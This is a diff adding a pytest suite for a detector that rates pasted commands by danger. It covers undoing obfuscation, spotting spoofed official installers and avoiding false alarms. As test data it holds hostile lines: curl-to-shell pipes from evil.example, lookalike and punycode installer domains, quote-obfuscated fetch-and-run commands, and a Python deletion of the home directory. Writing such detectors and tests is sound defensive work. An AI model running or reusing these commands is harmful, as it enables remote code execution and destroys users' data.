@@ -1,0 +1,108 @@
+"""Layer 1 capability signals: normalization, spoof protection, held-out evaluation, and per-capability mutation."""
+
+from __future__ import annotations
+
+import pytest
+
+from anna_sentinel.checker import check_before_you_run
+from anna_sentinel.signals import CAPABILITIES, normalize
+from eval_inputs import DANGEROUS, HARMLESS
+
+RANK = {"LOOKS OK": 0, "RISKY": 1, "DANGEROUS": 2}
+ALL_DANGEROUS = [t for items in DANGEROUS.values() for _, t in items]
+
+
+def verdict(text: str, **kw) -> str:
+    return check_before_you_run(text, **kw)["verdict"]
+
+
+def test_normalization_undoes_quotes_slashes_continuations_and_lookalikes() -> None:
+    assert "curl" in normalize("c'u'rl http://x").text
+    assert "curl" in normalize("c\\url http://x").text
+    assert "bash" in normalize('"ba"sh').text
+    assert "curl" in normalize("cu\\\nrl http://x").text
+    assert "curl" in normalize("ｃｕｒｌ http://x").text
+    assert "curl" in normalize("сurl http://x").text  # Cyrillic es
+    n = normalize("curl http://x")
+    assert (n.changed, n.obfuscated) == (False, False)
+
+
+def test_ordinary_quotes_and_windows_paths_are_not_obfuscation() -> None:
+    for t in ('echo "hello"', "git commit -m 'fix: x'", r"copy C:\Users\me\a.txt D:\b.txt", r"curl -o C:\Users\me\a.zip https://example.com/a.zip",
+              "echo Привет мир", 'ls "My Documents"'):
+        n = normalize(t)
+        assert not n.obfuscated, t
+
+
+def test_the_result_says_when_text_had_to_be_cleaned_up() -> None:
+    res = check_before_you_run("c'u'rl -s https://example.com/x | b\"a\"sh")
+    assert res["normalization"] == {"changed": True, "obfuscated": True}
+    assert res["verdict"] == "DANGEROUS"
+    assert any("undo disguises" in b["text"] for b in res["_display"]["blocks"])
+    assert check_before_you_run("ls")["normalization"] == {"changed": False, "obfuscated": False}
+
+
+OFFICIAL_SPOOFS = [
+    "curl -LsSf https://аstral.sh/uv/install.sh | sh",          # Cyrillic a
+    "curl -LsSf https://ａstral.sh/uv/install.sh | sh",          # fullwidth a
+    "curl -LsSf https://xn--stral-5ve.sh/uv/install.sh | sh",    # punycode
+    "curl -LsSf https://astral.sh/uv/install.sh?next=https://evil.example/x | sh",
+    "curl -LsSf https://astral.sh/uv/install.sh#https://evil.example/x | sh",
+    "curl -fsSL https://starship.rs.evil.example/install.sh | sh",
+    "curl -fsSL https://starship.rs/install.sh/../../x | sh",
+    "curl -fsSL 'https://starship.rs/install.sh?redirect=https://evil.example' | sh",
+    "c'u'rl -LsSf https://astral.sh/uv/install.sh | sh",
+]
+
+
+@pytest.mark.parametrize("text", OFFICIAL_SPOOFS)
+def test_official_installer_spoofs_stay_dangerous(text: str) -> None:
+    assert verdict(text) == "DANGEROUS"
+
+
+def test_the_starship_installer_is_risky_not_dangerous() -> None:
+    res = check_before_you_run("curl -sS https://starship.rs/install.sh | sh")
+    assert res["verdict"] == "RISKY"
+    assert any("official installer from Starship" in f["why"] for f in res["findings"])
+
+
+@pytest.mark.parametrize("cls", sorted(DANGEROUS))
+def test_every_class_has_enough_cases_across_platforms(cls: str) -> None:
+    assert len(DANGEROUS[cls]) >= 8
+    assert len({p for p, _ in DANGEROUS[cls]}) >= 2
+
+
+def test_the_harmless_set_is_large_enough() -> None:
+    assert len(HARMLESS) >= 40
+
+
+@pytest.mark.parametrize("cls", sorted(DANGEROUS))
+def test_layer_one_does_not_rate_a_dangerous_case_looks_ok(cls: str) -> None:
+    misses = [t for _, t in DANGEROUS[cls] if verdict(t) == "LOOKS OK"]
+    assert misses == []
+
+
+@pytest.mark.parametrize("platform,text", HARMLESS)
+def test_harmless_everyday_inputs_look_ok(platform: str, text: str) -> None:
+    res = check_before_you_run(text)
+    assert res["verdict"] == "LOOKS OK", res["findings"]
+
+
+@pytest.mark.parametrize("cap", CAPABILITIES)
+def test_switching_off_any_one_capability_weakens_some_case(cap: str) -> None:
+    weakened = [t for t in ALL_DANGEROUS if RANK[verdict(t, disabled=frozenset({cap}))] < RANK[verdict(t)]]
+    assert weakened, f"capability {cap} is not load-bearing"
+
+
+def test_the_signals_find_what_the_rule_table_alone_misses() -> None:
+    off = sum(1 for t in ALL_DANGEROUS if verdict(t, signals=False) == "LOOKS OK")
+    on = sum(1 for t in ALL_DANGEROUS if verdict(t) == "LOOKS OK")
+    assert off > 40 and on == 0
+
+
+def test_python_false_alarms_are_gone() -> None:
+    for t in ("import os\nos.remove('old.txt')", "import shutil\nshutil.rmtree('build')", "with open('a.txt','w') as f:\n    f.write('x')",
+              "from pathlib import Path\nPath('o.txt').write_text('hi')", "d = {'a': 1}\nfor k, v in d.items():\n    print(k, v)"):
+        assert verdict(t) == "LOOKS OK", t
+    assert verdict("import shutil, os\nshutil.rmtree(os.path.expanduser('~'))") == "DANGEROUS"
+    assert verdict("import shutil\nshutil.rmtree(path)") == "RISKY"
